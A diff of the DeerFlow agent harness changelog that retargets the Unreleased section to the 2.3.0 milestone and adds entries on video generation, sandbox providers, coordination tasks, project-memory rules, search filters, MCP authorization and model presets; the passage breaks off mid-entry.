@@ -7,11 +7,5007 @@ and this project adheres to [Semantic Versioning](https://semver.org/spec/v2.0.0
 
 ## [Unreleased]
 
-This section accumulates work toward the **2.2.0** milestone
-([2.2.0](https://github.com/bytedance/deer-flow/milestone/3)).
-This release closes that milestone with **439 merged pull requests**.
+This section accumulates work toward the **2.3.0** milestone
+([2.3.0](https://github.com/bytedance/deer-flow/milestone/4)).
 
 ### Added
+- **video-generation:** The bundled skill gains a commercial short-form ad and multi-shot
+  stitching workflow. A stdlib-only `scripts/preflight.py` deterministically validates 6-section
+  beat-synced plain-text prompts before rendering: contiguous timecodes, `@Image` mapping against
+  the reference list, caption and speech budgets enforced per type (English words matched with
+  NFC-normalized Unicode, Chinese characters counted separately, inline parenthetical performance
+  directions and `【caption】`/`<SFX>` spans transparent to the counts, an explicit `(music: ...)`
+  cue required per shot, and banned terms rejected). A POSIX `scripts/stitch.sh` concatenates two
+  or more generated clips: the default normalize mode inspects each input with ffprobe and
+  re-encodes through FFmpeg's concat filter to unify resolution, sample aspect ratio, frame rate,
+  pixel format and 48 kHz stereo audio (synthesizing trimmed silence for silent clips) while
+  preserving anamorphic display aspect ratio, and `--mode copy` keeps a lossless concat demuxer
+  pass; output replacement is atomic, so an existing file survives a failure. A new
+  `templates/commercial-short-ad.md` describes Track A (a single-pass 15s 9:16 ad) and Track B
+  (multi-shot 15-30s assembly from parallel `generate.py` calls plus `stitch.sh`), including
+  per-clip duration pass-through via `BYTEPLUS_AGENTPLAN_VIDEO_DURATION`/`MINIMAX_VIDEO_DURATION`
+  and provider-specific reference-image limits (MiniMax forwards only the first image as
+  `first_frame_image`, so at most one `@Image`). `SKILL.md` points to the template and lists the
+  new helpers, and offline unit tests cover both scripts. ([#8762])
+
+- **frontend:** The landing page is rebuilt around DeerFlow's original editorial design
+  system: a Warm Alabaster canvas with Deep Forest Pine as the single accent via
+  `--df-*` tokens in `globals.css` (full dark-mode variants, CTA buttons pinned to
+  `--df-cta` for WCAG AA contrast), self-hosted Newsreader, DM Sans and JetBrains Mono
+  webfonts with OFL notices, and a subtle dot-matrix background. The hero presents the
+  agent harness as an interactive three-tier architecture blueprint — entry and
+  triggers, the thread-isolated DeerFlow runtime, the plug-in execution plane — with
+  selectable workflow walkthroughs (research, sandbox, IM bot) that highlight the
+  modules each flow uses, in English and Chinese. The header, two-tier editorial
+  footer, mobile navigation, language switch and theme toggle form a shared landing
+  shell that the docs and blog surfaces reuse with synchronized `lang` attributes;
+  content sections (sandbox, skills, case study, community, what's new) are restyled
+  on the same tokens, an announcement banner joins the header, the GitHub-stars route
+  validates and caches the counts it renders, and landing E2E and unit tests cover the
+  new shell, hero and sections.
+  ([#8688])
+
+- **projects:** Proposed project-rule changes become an owner-reviewed queue instead of applying
+  directly. In Projects → Instructions → Project memory, **Track as rule** marks a fact for
+  management, and when extraction links a later change to that tracked rule and the Gateway can
+  verify the original user message, a **Changes to review** panel shows the current rule and the
+  proposed wording side by side while the old rule keeps applying. Owners choose **Replace rule**
+  with an exact excerpt of the quoted decision, **Withdraw only** when there is no successor, or
+  **Ignore suggestion**; an uncertain effective date or replacement is left for the owner to fill
+  in, and a hidden or deleted source cannot confirm a suggestion. The memory API returns
+  source-verified `pending_rule_changes` alongside `retained_rules` (paginated with
+  `next_proposals_offset`), confirming includes the card's `proposal_id` with its quoted message
+  and sequence on the lifecycle route, and
+  `DELETE /api/projects/{project_id}/memory/rule-proposals/{proposal_id}` ignores one
+  persistently — later suggestions do not undo that choice when the same source is reprocessed.
+  Extraction now holds paraphrases of the same decision for review, keeps unrelated facts in
+  ordinary memory between repeated rule excerpts, lets an independent extraction support a fact
+  across passes including case differences, and receives the ID and text of each active rule
+  verified for the originating turn even after the ordinary memory list trims it; review decisions
+  survive working-set limits. ([#8862])
+
+- **search:** DuckDuckGo `web_search` supports deployment-level `include_domains` and
+  `exclude_domains` tool options that post-filter returned results by URL host and subdomain
+  without rewriting the query with `site:` operators. Filtering only removes rows — inclusion can
+  return zero results, exclusion wins over inclusion, there are no refill requests, and
+  `max_results` stays an upstream count rather than a new local slice — while a fully filtered
+  page returns a successful empty envelope and omitted or empty lists keep the existing behavior;
+  the model-facing arguments and DDG image search are unchanged. Each list accepts at most 10
+  domains, normalized through IDNA2008 with UTS #46 mapping
+  (`deerflow.community.search_filters.normalize_domain`) and matched on exact host or subdomain
+  match while rejecting IP literals, credentials and operators; the shared module now also backs
+  Serper's existing filters, which keep the same key names. ([#8867])
+
+- **web-fetch:** Tier 1 `web_fetch` detects dynamic-page blind spots on the already-downloaded
+  HTML instead of silently returning a JS-shell stub. A stdlib-only
+  `deerflow.community.fetch_signals` parser inspects the raw document and extracted Markdown in a
+  few milliseconds, without launching a browser, for `js_required_shell`, `spa_empty_root`,
+  `low_text_heavy_script`, `interactive_chart_or_canvas` and `embedded_iframes`, filtering
+  tracking/ad/hidden iframes and inert `<template>`/`<noscript>` subtrees so static articles do
+  not escalate. The Jina `web_fetch_tool` appends a concise escalation note and structured
+  `deerflow_fetch_signals` artifact metadata to the ToolMessage when signals fire. The tool also
+  gains a configurable `max_chars` output cap (default 4096, invalid values fall back) sharing
+  `coerce_max_chars` and `truncate_markdown` with crawl4ai, so both providers coerce Unicode
+  digits and truncate with identical notices. `skills/public/deep-research/SKILL.md` documents
+  the tiered escalation protocol: keep broad discovery on parallel `web_search`/`web_fetch` and
+  escalate to an interactive browser or computer-use tool only when a signal fires and the
+  question depends on the JS-rendered content, or a truncation hides the target data.
+  ([#8788])
+
+- **projects:** Project owners can preserve confirmed versions of project-memory rules. New
+  `PUT /api/projects/{project_id}/memory/{fact_id}/lifecycle` accepts `operation: track` to keep
+  an admitted rule addressable after the working set trims it (with optional `effective_on`), and
+  `operation: retire` to withdraw or replace it with an effective date, a source thread, message
+  sequence and an exact quote from that user message, plus `successor_fact_id` or an exact
+  `successor_text` excerpt for a full replacement (both omitted means a plain withdrawal). The
+  Gateway stores approved versions and their sources alongside the working set, lets a later
+  decision attach a successor to a withdrawal while preserving the interval when the old rule was
+  unavailable, and answers as-of questions — "as of YYYY-MM-DD", "截至 YYYY-MM-DD",
+  "YYYY-MM-DD 当时" — by looking up that date, with current queries using the current UTC day.
+  `GET /api/projects/{project_id}/memory` reports `retained_rules` — active, withdrawn and
+  superseded versions with dates and recorded successor IDs, active first, text null when its
+  sources cannot be verified — paginated with `rules_limit` (1-100, default 30) and
+  `next_rules_offset`. New runs select at most two distinct rules from a version chain, surface a
+  status and any accessible withdrawal evidence for an unavailable rule, and stop before supplying
+  values from a different rule; resumed runs recover the requested date from the checkpoint and
+  clarification replies, even when compaction removed the earlier question. The ordinary facts
+  list and its promotion action exclude retained versions and case-insensitive copies, and
+  deleting a retained ID removes its copies in the same transaction. ([#8817])
+
+- **subagents:** An explicit subagent `skills` list now applies independently of the lead agent's
+  skill list. `resolve_subagent_skills()` in the subagent config keeps the old semantics for the
+  other cases — an unset list inherits the lead's `available_skills` and an empty list disables
+  skills — while a non-empty list selects that subagent's own discoverable and activatable skills,
+  still subject to host skill authorization when the subagent loads and activates them. The
+  allowed skill files materialize as an isolated sandbox skill view available to the subagent's
+  tools, including shell commands where enabled. A `task` subagent reuses the lead's sandbox when
+  the effective skill views match; a restricted subagent that needs its own view initializes a
+  deferred view on its first sandbox tool call and rolls back a failed or cancelled acquisition.
+  Separate views require a provider that can isolate skill files and share the thread's workspace,
+  uploads and outputs: local file-tool sandboxes and AIO with shared thread mounts qualify, while
+  copy-based providers such as OpenSandbox, Boxd, E2B and veFaaS fail closed with a sandbox tool
+  error. On those copy-based providers a live `task` can still share the lead's sandbox when both
+  agents use the default shared skill catalog and the lead's explicit `skills` list produces the
+  same effective view; embedded hosts injecting request-scoped `skill_storage` and durable
+  `batch_task` workers with restricted views always need shared thread storage. Unrestricted lead
+  agents skip the delegation projection entirely. Documented in `docs/guide/subagents.md`.
+  ([#8760])
+
+- **opensandbox:** `OpenSandboxProvider` gains an opt-in `sandbox.thread_workspace` setting
+  (`size`, `storage_class`, `claim_prefix`) that keeps a thread's `/mnt/user-data` (workspace,
+  uploads, outputs) on a PersistentVolumeClaim named `<claim_prefix><sandbox id>` (default prefix
+  `deerflow-ws-`) instead of inside the sandbox pod, so the files survive a pod replacement and a
+  Gateway restart. The provider creates the claim when it is missing (`ReadWriteOnce`,
+  `storage_class` or the cluster default) and never deletes it, so plan a cleanup job for emptied
+  claims. Before creating a sandbox it terminates any earlier remote still mounting the claim
+  (tagged with `deer_flow_workspace` metadata) and waits up to `ready_timeout`, so a crashed
+  Gateway cannot leave the single-holder RWO claim attached. Deleting an upload removes the live
+  sandbox's copy at once and a later sandbox drops uploads the Gateway no longer has when it
+  starts; deleting a thread empties the claim first and fails (keeping the thread) when that is
+  impossible. `SandboxProvider` grows `delete_thread_upload()` and `delete_thread_storage()` hooks,
+  deletions are recorded on the host and applied by the next remote under the shared
+  `deerflow.uploads.manager.upload_copy_lock`, and a live remote that cannot delete its copy is
+  retired instead of reused. Off by default, and for Kubernetes non-pooled sandboxes only:
+  Pool-backed creates are rejected, and a `BatchSandbox` template volume named `user-data` is
+  replaced by the claim. ([#8781])
+
+- **models:** The MiniMax and MiniMax CN setup-wizard presets offer `MiniMax-M3.1-Flash`, and a
+  managed MiniMax-M3.1-Flash profile declares vision plus required thinking
+  (`thinking: "required"`, `dialect: "none"`, `history: "preserve"`). The model always thinks and
+  rejects `thinking.type=disabled`, so it follows the M2.7 reasoning contract rather than M3's
+  optional one. `backend/docs/CONFIGURATION.md` lists the model next to the other MiniMax
+  examples. ([#8728])
+
+- **coordination:** Feishu private chats can start coordination tasks. On a deployment
+  with coordination and the notification outbox available, sending
+  `/task start <objective>` to a bound bot in a p2p chat creates a task and replies
+  with its Task ID while the Coordinator dispatches the work in the background, so the
+  chat stays usable during the run; the command is reserved for coordination only when
+  the capability is enabled and falls back to an enabled skill otherwise. When the task
+  ends, DeerFlow pushes a status card and, on success, the visible worker results and
+  saved artifacts to the original private chat — saved versions that share a filename
+  deliver separately, each file carries its own delivery retry, and the bot needs
+  Feishu's file upload permission (empty or over-limit files remain available through
+  the coordination artifact API). The task records the exact live Feishu DM binding as
+  `channel_origin` (migration 0064, kept out of public task views), and delivery
+  re-checks it before sending, so disconnecting or replacing the chat binding stops
+  future delivery from that task even if its execution is reauthorized, while Feishu
+  attachment-upload transport failures surface as retryable delivery failures. Delivery
+  rides the notification outbox's SQL database and channel connections, and the Feishu
+  notification preference applies.
+  ([#8607])
+
+- **usage:** Subagent batch item tokens count in thread and console usage. Batch items
+  run outside any run, so the run-based views never saw their tokens; the thread token
+  usage, console usage and console stats now add each item's stored usage — every
+  attempt's tokens, priced per model at its own rate with the configured cache-hit
+  price — to the totals, by model and, for a thread, to `by_caller.subagent`. Each
+  batch attempt stores its tokens per model together with the time its usage was
+  written, and windows are dated by the attempt that spent the tokens, so a manual
+  retry or lease renewal no longer moves earlier tokens into a later day or window.
+  New count fields `total_batch_items` (window) and `batch_items` (per day) count the
+  items included while `runs` stays a count of runs; the chat header refetches the
+  thread's usage when batch item counts move, also for a batch without a continuation,
+  and the usage page treats a window with only batch item usage as non-empty. Usage
+  stored before this change still counts, at the item's model and its old timestamp.
+  ([#8704])
+
+- **models:** NVIDIA NIM joins the managed model providers as the `nvidia` preset: an
+  OpenAI-compatible `ChatOpenAI` entry against `https://integrate.api.nvidia.com/v1`
+  (or a self-hosted NIM base URL), authenticated with `NVIDIA_API_KEY`, defaulting to
+  the vision-capable `nvidia/nemotron-3.5-super-vl-120b-a12b` with `request_timeout:
+  600.0`, `max_retries: 2`, `max_tokens: 8192` and `temperature: 0.7` defaults. The
+  setup wizard accepts any exact model ID the endpoint serves instead of only the
+  preset entry and infers vision support for the default model, and the written
+  provider config documents `NVIDIA_API_KEY` alongside the other provider credentials.
+  ([#8708])
+
+- **byteplus-agentplan:** BytePlus Agent Plan joins as a one-key provider across LLM,
+  image and video generation. The `video-generation` skill gains a `byteplus_agentplan`
+  provider for Seedance 2.5 (`dreamina-seedance-2.5` default, `-flash` variant):
+  reference images forward as `role: "reference_image"` data URLs, native audio is on
+  by default (`BYTEPLUS_AGENTPLAN_GENERATE_AUDIO`), model/resolution/duration override
+  via `BYTEPLUS_AGENTPLAN_VIDEO_MODEL`, `..._RESOLUTION` and `..._DURATION`, downloads
+  enforce same-origin redirects and trust BytePlus TOS storage hosts by default with
+  extras via `BYTEPLUS_AGENTPLAN_VIDEO_DOWNLOAD_HOSTS`, and HTTP 403 rejections explain
+  which plan tiers include video and where to upgrade. The `image-generation` skill
+  gains the same provider for Seedream (`dola-seedream-5.0-pro` default, `5.5`,
+  `5.0-flash`; `BYTEPLUS_AGENTPLAN_IMAGE_MODEL` and `..._IMAGE_SIZE` overrides, aspect
+  ratios mapped to plan sizes) with JSON reference images and decode-before-write
+  validation, and the same `BYTEPLUS_AGENTPLAN_API_KEY` also powers `ppt-generation`
+  slide rendering. On the model side, `byteplus-agent-plan` joins
+  `managed_model_providers.py` with the Ark Agent Plan endpoint
+  (`https://ark.ap-southeast.bytepluses.com/api/plan/v3`), a six-model
+  Dola-Seed/DeepSeek/Seed catalog with per-model vision and `extra_body` thinking
+  presets, and the setup wizard offers BytePlus Agent Plan, forwarding
+  `BYTEPLUS_AGENTPLAN_API_KEY` into `sandbox.environment` only behind an explicit
+  opt-in because it exposes the key to every command-enabled sandbox run.
+  ([#8701])
+
+- **sandbox:** Run `error` events carry structured error details alongside `message`
+  and `name`. When the failing exception exposes a `details` dict, the event includes
+  its string `code` plus `retryable` and a finite `retry_after_seconds` when present —
+  booleans, NaN and infinities are omitted, since a bare non-finite token breaks the
+  LangGraph SDK's event-frame parsing — while errors without a string code keep the old
+  shape. `SandboxCapacityExceededError` arrives as `SANDBOX_CAPACITY_EXCEEDED` with a
+  retry hint, and the web UI shows a neutral "Sandboxes are temporarily unavailable.
+  Please try again shortly." toast instead of the provider's raw text, a wording chosen
+  because the same error also fires while a provider's capacity store is initialising
+  or shutting down. Documented in `backend/docs/API.md`.
+  ([#8697])
+
+- **scheduler:** Scheduled tasks can delegate to subagents. A `subagent_enabled` flag
+  (default `false`) on the Scheduled Tasks create and update API opts a task's
+  automatic runs and manual trials into delegation, persisted on the task (migration
+  0063); PATCH omission or `null` preserves the setting. Opted-in runs carry
+  `subagent_enabled` in the run context over the Gateway-to-worker path, including
+  queued batches recovered after a restart, while agent allowlists and runtime capacity
+  limits still apply. Unattended guidance also carries through delegation in ordinary
+  and durable form: native subagents inherit the unattended policy's clarification ban
+  and disabled tools via `RunInteractionPolicy.apply_to_subagent`, including when a
+  durable batch resumes after a restart, and when a run lacks follow-up authority the
+  `batch_task` tool hides its `continuation` argument from the model
+  (`restrict_batch_continuation`) instead of only rejecting it after the fact.
+  ([#8598])
+
+- **runtime:** Queued Web messages can carry file attachments. `POST
+  /api/threads/{thread_id}/runs/{run_id}/inputs` accepts multipart form data with the
+  JSON in `input` and one `files` part per file — `mode` must be `queue`, the text may
+  be empty when files are present, and upload limits and thread write permission apply —
+  while the input receipt and `GET /api/threads/{thread_id}/inputs` show each
+  attachment's name and size. Uploads are staged under the thread's hidden
+  `.queued-uploads` directory, outside the sandbox view, and become readable by the
+  Agent only when the queued message's run starts: publication links each staged copy
+  into the thread's uploads under the requested filename when it is free, picks the
+  next available name otherwise, and remembers that choice so a publication retry keeps
+  the same name. The input stays dispatching until the files are published; if the run
+  stops before publication starts, or publication fails before the Agent receives the
+  message, the same input can be removed or retried without another upload, and an
+  uncertain dispatch or publication outcome reuses the accepted run instead of applying
+  the message twice. On startup the Gateway removes abandoned staging directories older
+  than 24 hours. Remote sandboxes without thread-data mounts need Python 3 to publish
+  queued attachments and reconcile partial transfers, and the nginx config gives the
+  inputs endpoint a 101M body limit so multipart framing fits alongside the 100 MiB
+  attachment budget.
+  ([#8487])
+
+- **sandbox:** OpenSandbox accepts `overflow_policy: reject`, turning `replicas` into a
+  process-local hard cap. The default `wait` keeps the legacy soft cap, which can exceed a
+  namespace ResourceQuota because multi-process discovery is not implemented; with `reject` the
+  provider counts active sandboxes, the warm pool and in-flight create reservations, and a full
+  pool with no warm sandbox to evict raises `SandboxCapacityExceededError` before calling the SDK,
+  with a 30-second retry hint. Failed creates release their reservations. `burst` remains E2B-only:
+  OpenSandbox logs a warning and keeps the soft cap. Protect a quota only when one Gateway process
+  owns the provider and `replicas` fits its capacity.
+  ([#8639])
+
+- **sandbox:** The AIO Kubernetes provisioner sizes each new sandbox Pod's container from
+  configurable resources instead of the hard-coded `cpu` 100m/1000m, `memory` 256Mi/1Gi and
+  `ephemeral-storage` 500Mi/500Mi. Set `provisioner.sandboxResources` in Helm values (unknown
+  resource names are rejected at chart render time) or the `SANDBOX_CPU_REQUEST`/`SANDBOX_CPU_LIMIT`,
+  `SANDBOX_MEMORY_REQUEST`/`SANDBOX_MEMORY_LIMIT` and
+  `SANDBOX_EPHEMERAL_STORAGE_REQUEST`/`SANDBOX_EPHEMERAL_STORAGE_LIMIT` environment variables on a
+  standalone provisioner; startup validates each quantity and rejects a request above its limit.
+  The separate `provisioner.resources` Helm value continues to size the provisioner container
+  itself. ([#8575])
+
+- **coordination:** Coordinator tasks decompose atomically. Creating a task with
+  `"coordinator": true` starts a planning run on the default model with two tools — `inspect_task`
+  reads the root and recent child statuses, `submit_task_decision` commits up to eight child tasks
+  in dependency order — applies the configured PII redaction to user text before each model call,
+  and retries a planning step once after a transient provider error or malformed tool call. The
+  Gateway binds an accepted decision to the planner's run, the root revision and the covered input
+  sequence under the same tree lock cancellation uses, records the child IDs and worker assignments
+  together (a retry reuses them, a changed decision conflicts), admits a queued child when its
+  prerequisites succeed, freezes the visible prerequisite reply text into the dependent worker's
+  input, and settles the dependents of an unsuccessful prerequisite as failed. Planned children
+  inherit the root's saved run settings and share its revocable authorization; after a restart the
+  Gateway continues from the saved decision or retries a planner interrupted before it committed
+  (migration 0061). ([#8558])
+
+- **vefaas-sandbox:** Opt-in lifecycle controls: boot from a base `snapshot_id`, pause idle
+  sandboxes (`pause_on_idle`, `auto_pause`) with automatic resume discovery, create and restore
+  thread-scoped snapshots on idle (`snapshot_on_idle`, `snapshot_type`, `snapshot_retention_days`,
+  `max_snapshots_per_sandbox`) with retention pruning, and asynchronous image precache
+  (`precache_images`, `precache_on_startup`). Speculative prewarm (`sandbox.prewarm: true`) now also
+  applies to the veFaaS provider, overlapping sandbox creation with the first model turn. Restoring
+  a snapshot preserves its workspace and outputs while refreshing `/mnt/skills` and host `uploads/`.
+  ([#8513])
+
+- **mcp:** `mcp_agent_auth` bindings can declare `grants: runtime`: `config.yaml` keeps only the
+  server, agent and OAuth client, and an administrator maintains the owners and approved definition
+  digests through `/api/mcp/agent-auth`, stored with the `agent_storage` backend
+  (`mcp_agent_grants`, migration 0062). Changes apply without a Gateway restart: run admission reads
+  the current grant and every protected call rechecks the owners, so removing an owner denies the
+  next call and removing a digest stops new runs while admitted runs keep their definition. A grant
+  records the agent, server, destination and OAuth client it was approved for and reports `approval`
+  as `current`, `stale`, `none`, `config` or `retired`; a grant that no longer matches admits nobody
+  and keeps its owners reserved until it is replaced or deleted, and a runtime binding without a
+  grant admits nobody. `grants: config` (the default) behaves as before. ([#8512])
+
+- **crawl4ai:** `web_fetch` accepts an optional `max_chars` output cap (default
+  4096). A page cut at the cap ends with a note giving the kept and total
+  length. ([#8553])
+
+- **coordination:** Worker task creation accepts an optional `run` object with `recursion_limit`,
+  `thinking_enabled` and `is_plan_mode`, persisted on the task (migration 0060,
+  `coord_tasks.run_settings`) and applied to every admitted run, including follow-ups, approval
+  responses and restart recovery, instead of the fixed `subagent_enabled: true` context. Each
+  admission caps a requested recursion limit at the Gateway's current `max_recursion_limit`; the
+  task view shows the settings in `task.run_settings`, and reusing a create request ID with changed
+  settings returns HTTP 409. ([#8540])
+
+- **sandbox:** New BytePlus veFaaS cloud sandbox provider. Each thread sandbox runs on
+  BytePlus Function Service Cloud Sandbox: the OpenAPI v4 control plane is signed with
+  SigV4 directly over `httpx` (no cloud SDK dependency) and the data plane reuses
+  `AioSandbox` over the Sandbox App's unified access domain. The provider advertises
+  per-agent skill isolation with staged `tar.gz` skill projections, supports optional
+  scope-scoped TOS mounts or automatic output mirroring on release, and verifies
+  bootstrap before adopting a recycled instance so a teardown still in progress is
+  never handed out. Configure under `sandbox.vefaas`; see the provider README.
+  ([#8449])
+
+- **subagents:** New read-only operator script `backend/scripts/subagent_history_inventory.py`
+  inventories a parent thread's child `task()` checkpoint histories in the file-backed SQLite
+  database: per `checkpoint_ns` execution and parent run identity plus checkpoint and write row
+  counts, read in one SQLite snapshot so a concurrent WAL commit cannot split it and without loading
+  payloads. Documented in the subagents guide under "Inspect one thread's child history".
+  ([#8520])
+
+- **auth:** Personal access tokens gain `agents:read`/`agents:write` on `/api/agents`, PAT-only
+  `schedules:read`/`schedules:write` on the `/api/scheduled-tasks` subtree, and
+  `subagents:read`/`subagents:write` on `/api/subagents`, so a deploy pipeline can manage agent,
+  schedule and managed-subagent configuration without a password session. `GET /api/v1/auth/me`
+  admits any PAT so automation can confirm its account. Scheduled-task routes keep their
+  `threads:*`/`runs:create` checks, and managed-subagent writes admit only an admin's token holding
+  `subagents:write`; every other admin route stays PAT-denied. ([#8514])
+
+- **task-continuity:** `history_search` accepts `order: "latest"` to search newest
+  first: active messages from newest to oldest, then archived sources from the newest
+  reachable batches in checkpoint order. The default relevance ranking could bury a
+  recent correction behind older drafts and push it past the eight-result limit;
+  `order` defaults to `"relevance"` and existing calls are unchanged. ([#8506])
+
+- **coordination:** Managed tasks recover across Gateway restarts and authorization changes. Dispatch
+  saves a task-scoped Worker grant (expiring after 24 hours) that the Gateway revalidates against the
+  owner's account, session and permissions on each host operation, and can mint a grant for an
+  authenticated IM adapter from the sender's channel connection. On startup and periodically the
+  Gateway reconciles open tasks: it observes live Runs, records results from committed terminal
+  evidence, retries frozen admissions with their original idempotency key, and resumes a Run
+  interrupted by shutdown from its pending checkpoint or settles it from the durable outcome. The task
+  view reports `authorization_required` when the grant or permissions no longer cover the work, and
+  accepted task creations and inputs replay to their original receipts. Migration 0059.
+  ([#8439])
+
+- **setup:** The setup wizard offers Rapid-MLX, a keyless OpenAI-compatible local
+  inference provider for Apple Silicon. Selecting **Rapid-MLX (local)** accepts or
+  edits the default `http://127.0.0.1:8000/v1` endpoint, asks for the exact model ID
+  from `GET /v1/models`, and writes a non-secret `api_key: not-required` placeholder
+  instead of prompting for a key. Any provider entry that ships a `base_url` now
+  prompts for it, not only OpenRouter and vLLM. ([#8476])
+
+- **agent-teams:** The agent-teams extension can keep team state and immutable file bytes in
+  PostgreSQL: set `storage_url` (and optionally `storage_schema`, default `agent_teams`)
+  instead of SQLite's `storage_path`. A session advisory lock admits one active Gateway per
+  database/schema and serializes storage transactions on that connection, making owner
+  team-count and file-byte quota checks atomic across concurrent requests; losing storage
+  ownership or connectivity drains the workers and needs a Gateway restart, with
+  **Manage → Reconnect** reconciling retained jobs afterwards.
+  ([#8325])
+
+- **skills:** An embedding host can inject request-scoped skill storage instead
+  of relying on the user-scoped default. `SkillActivationMiddleware` accepts an
+  optional `skill_storage`, and the injected instance is shared across skill
+  discovery, slash activation, skill-read canonicalization and the lead-owned
+  sandbox projection (`assemble_lead_agent` gained the same parameter). The
+  storage's container root must match `app_config.skills.container_path` and
+  is validated at assembly; the projection provider can place the thread's
+  skill view at the run user's path even when the injected storage is not
+  user-scoped. ([#8235])
+
+- **mcp:** Remote MCP servers support per-user browser authorization. An operator opts a Streamable
+  HTTP server in with a `user_oauth` block in `extensions_config.json` (authorization code with S256
+  PKCE; HTTPS required, loopback callbacks excepted), and each user connects their account under
+  **Capability Center → Tools & integrations → My MCP connections**; browsing and invoking then use
+  the user's upstream permissions, and a disconnect takes effect before the next dispatch, including
+  across Gateway hosts. Foreground lead-agent chat supports these connections; subagents, scheduled
+  runs and IM keep their existing credential modes, and a saved grant can be cleared after the
+  operator removes the server's configuration. Migration 0058; requires SQLite or PostgreSQL and the
+  credentials key.
+  ([#8425])
+
+- **extensions:** New `deerflow-extension-run-postmortem` example turns one sealed run's evidence into
+  a verdict, an anomaly list, a bounded timeline and a shareable Markdown postmortem, using only the
+  public extension API (`CompletedRunEvidenceReader`, the request-scoped visibility reader and the
+  snapshot owner binding). Partial seals, unexplained short reads and host-truncated payloads surface
+  as `evidence_incomplete`/`evidence_truncated` anomalies and caveats instead of silently shrinking
+  the report. Listed in the frontend extension catalog.
+  ([#8411])
+
+- **opensandbox:** The OpenSandbox provider accepts SDK 1.x (`opensandbox>=1.1.0,<2.0.0`; lock
+  0.1.15 → 1.2.1). SDK 0.1.x omitted `OPEN-SANDBOX-API-KEY` on execd calls routed through the server
+  proxy (`use_server_proxy: true`); from 1.1.0 the SDK attaches the key in proxy mode and still never
+  in direct mode. Every SDK call the provider makes keeps its signature in 1.x.
+  ([#8403])
+
+- **voice-input:** Composer dictation now transcribes through an operator-configured STT
+  service instead of the browser's Web Speech API. A new optional `voice_input:` config block
+  (OpenAI-compatible `base_url`, `model`, optional `api_key` and ISO-639-1 `language`,
+  `max_audio_bytes`, `max_duration_seconds`, `timeout_seconds`) adds the authenticated
+  `POST /api/voice-input/transcribe` route, which streams the recording to the provider, caps
+  the upload and the provider response, and never surfaces provider URLs, keys or response
+  bodies. nginx forwards the audio with a 25 MB body limit, and the features API publishes the
+  limits so the composer records within them. Without the block the microphone stays hidden.
+  ([#8286])
+
+- **coordination:** Tasks can run on managed worker threads. `POST /api/coordination/tasks` dispatches
+  a task (optionally in a project) on a SQL-backed installation and replaying the request reuses the
+  worker; follow-up messages sent to the worker thread queue in a pollable inbox
+  (`GET /api/coordination/tasks/{task_id}/inputs`). The Gateway freezes each turn before admission and
+  locks the task tree, so outstanding inputs run when the current run stops. Completed tasks capture
+  presented files with SHA-256 hashes under the existing archive budgets and list them at
+  `GET .../artifacts`; `POST .../cancel` with `expected_revision` answers HTTP 202 `cancelling` while
+  confirmation continues in the background. Task, frozen inputs, native run IDs and artifact contents
+  survive a Gateway restart. Migration 0057.
+  ([#8387])
+
+- **helm:** `image.gatewayTag`, `image.frontendTag` and `image.provisionerTag` override
+  `image.tag` for one image, empty by default, so a backend rebuilt on top of a release no
+  longer forces re-tagged frontend and provisioner copies. A non-string tag fails the render
+  naming `--set-string`, checked with `typeIs` so the `json.Number` a parent chart passes for
+  an unquoted number (`7.0` rendering as `7`) is rejected too.
+  ([#8337])
+
+- **coordination:** A durable task-coordination repository
+  (`deerflow.persistence.coordination`) persists units of work and their ordered follow-up
+  inputs, independent of Thread and Run IDs, so work identity survives a later execution
+  moving to a different agent or thread. Creation and input submission deduplicate per request
+  ID (reusing one with changed content conflicts), inputs take consecutive sequence numbers,
+  dependencies are immutable, and cancellation marks the open subtree and advances execution
+  epochs in one transaction. Mutations in one task tree lock its root; host admission, run
+  control and artifact authorization stay with the execution integration.
+  ([#8346])
+
+- **sandbox:** New boxd provider (`deerflow.community.boxd_sandbox:BoxdSandboxProvider`): each
+  user/thread scope runs in an isolated boxd machine, a new machine receives the thread's
+  files and skills before it is handed out, release mirrors outputs back to thread storage,
+  and released machines wait in the shared warm pool. The boxd SDK ships as the optional
+  `deerflow-harness[boxd]` extra.
+  ([#8314])
+
+- **search:** New DeepSeek `web_search` provider
+  (`deerflow.community.deepseek.tools:web_search_tool`) that calls Chat Completions with the
+  server-side `deepseek_web_search` tool. `DEEPSEEK_API_KEY` authenticates and `thinking: true`
+  enables DeepSeek's multi-step thinking search, independent of the main model (default model
+  `deepseek-flash`). Results are deduplicated under the shared public-URL policy, sources the
+  answer cites rank first, and retained sources with valid citation ranges carry a
+  response-local `source_id` plus a top-level `citations` list pairing each `excerpt` with its
+  `source_ids`.
+  ([#8299])
+
+- **acp:** Pi joins the external coding agents as `acp_agents.pi`, run through the community
+  `pi-acp` adapter (`command: pi-acp`, or `npx` with `args: ["-y", "pi-acp"]` to fetch it on
+  demand). It needs Node.js 22+, pi 0.81.0+ and both packages on the Gateway PATH, with pi's
+  provider credentials configured for the user that runs the Gateway; a missing binary now
+  returns Pi-specific install guidance.
+  ([#8293])
+
+- **extensions:** Workflow launches from an authenticated browser session can opt in to
+  unattended recovery after a Gateway restart. The launch captures the session's authority
+  ceiling into a bounded, revocable grant on the workflow record, and a new
+  `agent_runs_restore` host capability (`restore_delegated_authority`, with `capture_authority`
+  on agent-run handles) resumes recoverable records through the existing journal-replay path
+  without a sign-in. An extension-supplied validator re-checks expiry and revocation on every
+  operation, and each operation also rechecks account disablement, which `token_version` does
+  not reflect. Single-Gateway SQLite stores only; clustered stores and uncertain admissions
+  stay on the manual path.
+  ([#8289])
+
+- **opensandbox:** `sandbox.resource` and `sandbox.resource_requests` set each sandbox's
+  limits and requests as maps of Kubernetes quantities (`{cpu: "2", memory: 4Gi}`), forwarded
+  to `SandboxSync.create()`. Every sandbox previously got the SDK default of 1 CPU / 2Gi and
+  the server's default requests, so heavy workloads could not get more and quota-tight
+  clusters could not ask for less. Only Kubernetes runtimes apply requests (an omitted request
+  defaults to its limit, including the SDK defaults when `resource` is unset); blank names or
+  quantities and zero, negative or non-finite numbers fail at provider startup.
+  ([#8305])
+
+- **artifacts:** Selecting text in a Markdown artifact or its source editor
+  opens a selection toolbar. **Add to conversation** attaches the passage to
+  the main composer and **Ask in side chat** quotes it into a side chat with
+  the file path and source line range, and several quotations can be stacked
+  before sending. For a writable output file, **Rewrite selection** runs the
+  change in side chat and **Apply to draft** replaces exactly the selected
+  source range after a review step — nothing writes to the file until an
+  explicit save through the existing revision check. Pending rewrites survive
+  panel switches but are cancelled by a changed draft or revision, a new run,
+  a conversation switch or cleared references. Selections support up to
